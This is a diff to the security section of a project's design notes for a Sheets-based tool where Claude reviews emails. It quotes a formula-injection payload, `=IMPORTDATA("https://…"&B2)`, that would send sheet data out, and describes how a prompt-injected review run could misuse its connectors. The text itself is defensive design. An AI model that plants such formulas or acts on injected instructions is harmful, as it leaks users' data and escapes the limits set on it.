@@ -133,6 +133,24 @@ being influenced by what it reads, so the design assumes it sometimes will be, a
 - **Every change is recorded** in Last Change and the Status note, and Sheets keeps version history.
 - Claude never touches Gmail. Only the Apps Script does, inside your own Google account. There's no web app, so
   nothing is reachable from outside the account.
+- **No formulas from the email sync either.** The sync writes the sender's name and the role it finds straight into
+  new rows, with no model involved. `notFormula()` drops a leading `=`, `+`, `-` or `@`, so a sender named
+  `=IMPORTDATA("https://…"&B2)` can't run as a formula and send the sheet away (`test/formulas.test.js`).
+
+**The limit of all this.** The checks above cover what the review task *writes into Review Answer*. They can't cover
+what a hijacked run *does*: "only `get_values` and `update_values`, only on Review Answer cells" is a line in the
+task's prompt, and a prompt is exactly what an injection gets around. With write access to the Sheet, a hijacked run
+could edit any cell directly; with other connectors (Drive, a browser, a shell), it could reach much more. So the
+task's own settings have to do the enforcing:
+- **Give the task only the Google Sheets connector.** Turn every other connector off for it.
+- **Never run it with permissions bypassed.** In a mode that asks before tools, an unattended run that strays stops
+  at a prompt instead of acting.
+
+Then the worst a hijacked run can do is edit the Sheet, which version history can undo.
+
+**Revisit when** you want to close this fully: have `Code.gs` call the Claude API itself with the saved email and
+check the JSON it gets back. A model with no tools can only return text, and the code already checks that text. The
+cost is an API key in the script's properties and a small charge per email.
 
 **Proven by tests.** `test/answers.test.js` plays a model that's been hijacked: it sends disallowed statuses, made-up
 companies, formulas, extra fields and malformed JSON, and checks each one is refused. A property test sends thousands
